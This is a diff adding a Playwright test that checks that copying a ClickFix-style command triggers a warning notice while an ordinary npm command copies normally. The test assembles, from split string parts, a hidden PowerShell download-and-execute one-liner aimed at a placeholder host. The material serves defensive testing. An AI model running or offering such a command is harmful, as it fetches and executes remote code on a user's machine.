@@ -82,6 +82,36 @@ for (const csp of VARIANTS) {
       await expectBlocked(page);
     });
 
+    test('2c. the user selecting a ClickFix command and pressing Ctrl+C gets the notice', async ({
+      page,
+      site,
+    }) => {
+      await open(page, site.url(csp));
+      const select = (parts: string[]) =>
+        page.evaluate((p) => {
+          let box = document.getElementById('user-copy') as HTMLTextAreaElement | null;
+          if (!box) {
+            box = document.createElement('textarea');
+            box.id = 'user-copy';
+            document.body.append(box);
+          }
+          box.value = p.join('');
+          box.focus();
+          box.select();
+        }, parts);
+      // Built from parts: the full command is never in this file (Defender).
+      await select(['power', 'shell -w hidden -c "i', 'ex(i', "wr 'https://example.invalid/u')\""]);
+      await page.keyboard.press('ControlOrMeta+C');
+      await expectBlocked(page);
+
+      // An ordinary selection is copied as is, with no dialog.
+      await select(['npm install ', 'left-pad']);
+      await page.keyboard.press('ControlOrMeta+C');
+      await page.waitForTimeout(200);
+      await expect(overlay(page)).toHaveCount(0);
+      expect(await readClipboard(page)).toBe('npm install left-pad');
+    });
+
     test('3. pasting a fake national ID asks first: Enter pastes masked, Esc cancels', async ({
       page,
       site,
